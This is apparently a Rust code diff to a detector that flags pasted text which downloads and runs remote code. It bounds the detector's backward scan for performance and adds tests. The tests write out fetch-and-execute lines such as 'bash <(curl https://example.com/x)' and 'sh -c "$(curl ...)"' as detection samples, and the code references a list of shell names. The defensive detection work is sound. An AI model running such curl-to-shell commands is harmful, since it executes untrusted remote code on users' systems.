@@ -374,6 +374,13 @@ fn is_shell_word(word: &str) -> bool {
         .rsplit('/')
         .next()
         .unwrap_or("");
+    is_shell_base(base)
+}
+
+/// Is `base` (already reduced to the final path
+/// component, with no trimming left to apply) a
+/// shell/interpreter name?
+fn is_shell_base(base: &str) -> bool {
     const SHELLS: &[&str] = &[
         "sh",
         "bash",
@@ -565,17 +572,51 @@ fn remote_exec(text: &str) -> bool {
                 // of collecting the whole line prefix per
                 // occurrence (quadratic on a repeated
                 // fetching substitution at the paste cap).
+                // Words alone do not bound the scan: one
+                // spaceless giant word (dense markers with
+                // no whitespace, e.g. "`curl" repeated to
+                // the paste cap) walks to offset 0 for
+                // every marker. Also bound the bytes
+                // scanned backwards to a fixed window
+                // ending at the marker, cut at a char
+                // boundary. 1024 bytes is generous for a
+                // real wrapper prefix — a shell path,
+                // flags, assignments and the substitution
+                // itself sit well inside it, and the
+                // 16-word bound already gives up on
+                // wrappers further back than that — while
+                // keeping the per-marker cost constant, so
+                // the whole scan stays linear-ish in the
+                // input size. The tradeoff: a wrapper
+                // separated from the marker by more than
+                // the window (a >1 KiB intervening word or
+                // whitespace run on the same line) is no
+                // longer seen. A word cut by the window is
+                // never treated as a complete word, so
+                // truncation cannot invent an eval/source/
+                // -c match; it still counts as a shell
+                // when its final path component is one,
+                // which is exact for a suffix (the part
+                // before the last '/' is discarded by
+                // is_shell_word anyway), so even a shell
+                // path longer than the window is caught.
                 // Byte-fast backward step: ASCII whitespace
                 // is the hot path; a non-ASCII byte decodes
                 // the exact previous char.
+                const MAX_BACKSCAN_BYTES: usize = 1024;
                 let bytes = text.as_bytes();
+                let mut floor = at.saturating_sub(MAX_BACKSCAN_BYTES);
+                while floor < at && !text.is_char_boundary(floor) {
+                    floor += 1;
+                }
                 let mut before: [&str; 16] = [""; 16];
                 let mut count = 0usize;
+                let mut cut_word_is_shell = false;
                 let mut end = at;
                 'words: while count < before.len() {
                     // Skip whitespace backwards, never
-                    // crossing a newline.
-                    while end > 0 {
+                    // crossing a newline or the byte floor.
+                    while end > floor {
                         match bytes[end - 1] {
                             b'\n' => break 'words,
                             b' ' | b'\t' | b'\r' | 0x0b | 0x0c => end -= 1,
@@ -589,11 +630,11 @@ fn remote_exec(text: &str) -> bool {
                             _ => break,
                         }
                     }
-                    if end == 0 {
+                    if end == floor {
                         break;
                     }
                     let mut start = end;
-                    while start > 0 {
+                    while start > floor {
                         match bytes[start - 1] {
                             b'\n' | b' ' | b'\t' | b'\r' | 0x0b | 0x0c => break,
                             byte if byte >= 0x80 => {
@@ -606,19 +647,33 @@ fn remote_exec(text: &str) -> bool {
                             _ => start -= 1,
                         }
                     }
+                    if start == floor && floor > 0 {
+                        // The word may continue before the
+                        // window. It is complete only when
+                        // the char before the floor is
+                        // whitespace (or a newline).
+                        let prev = text[..floor].chars().next_back().unwrap_or(' ');
+                        if !prev.is_whitespace() {
+                            let cut = text[start..end].trim_end_matches(|c| {
+                                matches!(c, '"' | '\'' | '`' | '(' | ')' | ';' | '&')
+                            });
+                            cut_word_is_shell = cut
+                                .rfind('/')
+                                .is_some_and(|slash| is_shell_base(&cut[slash + 1..]));
+                            break;
+                        }
+                    }
                     before[count] = &text[start..end];
                     count += 1;
                     end = start;
                 }
                 let before = &before[..count];
+                let has_shell = cut_word_is_shell || before.iter().any(|w| is_shell_word(w));
                 let executes = if process {
-                    before
-                        .iter()
-                        .any(|w| is_shell_word(w) || matches!(*w, "source" | "."))
+                    has_shell || before.iter().any(|w| matches!(*w, "source" | "."))
                 } else {
                     before.iter().any(|w| *w == "eval")
-                        || (before.iter().any(|w| is_shell_word(w))
-                            && before.iter().any(|w| *w == "-c"))
+                        || (has_shell && before.iter().any(|w| *w == "-c"))
                 };
                 if executes {
                     return true;
@@ -1592,6 +1647,66 @@ mod tests {
         );
         let wrapped = format!("{noise}\nbash <(curl https://example.com/x)");
         assert!(remote_exec(&wrapped));
+        // Spaceless cap shape: dense markers with no
+        // whitespace at all, so the 16-word bound alone
+        // still walks one giant word to offset 0 per
+        // marker. The backward byte bound must keep
+        // this linear-ish too, and a real wrapper after
+        // the noise still counts.
+        let dense = "`curl".repeat(MAX_PASTE_BYTES / 5);
+        let start = std::time::Instant::now();
+        assert!(!remote_exec(&dense));
+        assert!(
+            start.elapsed() < std::time::Duration::from_secs(20),
+            "remote_exec spaceless cap shape too slow: {:?}",
+            start.elapsed()
+        );
+        let wrapped = format!("{dense}\nbash <(curl https://example.com/x)");
+        assert!(remote_exec(&wrapped));
+    }
+
+    #[test]
+    fn remote_exec_backscan_byte_bound_guards() {
+        // Normal wrappers with long-but-plausible
+        // prefixes inside the byte window still fire:
+        // a long shell path, and a shell/-c pair with a
+        // long intervening word.
+        let long_path = format!("/{}/bash <(curl https://example.com/x)", "a/".repeat(100));
+        assert!(remote_exec(&long_path), "long shell path missed");
+        let long_arg = format!(
+            "sh -c {} \"$(curl https://example.com/x)\"",
+            "x".repeat(300)
+        );
+        assert!(remote_exec(&long_arg), "shell/-c with long arg missed");
+        // A shell path longer than the whole window
+        // still fires: the cut word's final path
+        // component is exact even when its start is
+        // outside the window.
+        let huge_path = format!("/{}/bash <(curl https://example.com/x)", "a/".repeat(600));
+        assert!(remote_exec(&huge_path), "huge shell path missed");
+        let huge_path_c = format!(
+            "/{}/bash -c \"$(curl https://example.com/x)\"",
+            "a/".repeat(600)
+        );
+        assert!(remote_exec(&huge_path_c), "huge shell path with -c missed");
+        // Truncation must not invent a wrapper: a giant
+        // spaceless word merely ending in eval/bash (no
+        // whitespace or '/' before it) is not a wrapper
+        // word, however the byte window cuts it.
+        let glued_eval = format!("{}eval \"$(curl https://example.com/x)\"", "x".repeat(2000));
+        assert!(!remote_exec(&glued_eval), "glued eval flagged");
+        let glued_bash = format!("{}bash <(curl https://example.com/x)", "x".repeat(2000));
+        assert!(!remote_exec(&glued_bash), "glued bash flagged");
+        // A window cut landing inside a multi-byte char
+        // is moved to a char boundary, never a panic,
+        // at either parity.
+        for extra in ["", "x"] {
+            let wide = format!(
+                "{extra}{} \"$(curl https://example.com/x)\"",
+                "é".repeat(1500)
+            );
+            assert!(!remote_exec(&wide), "wide-char noise flagged");
+        }
     }
 
     #[test]
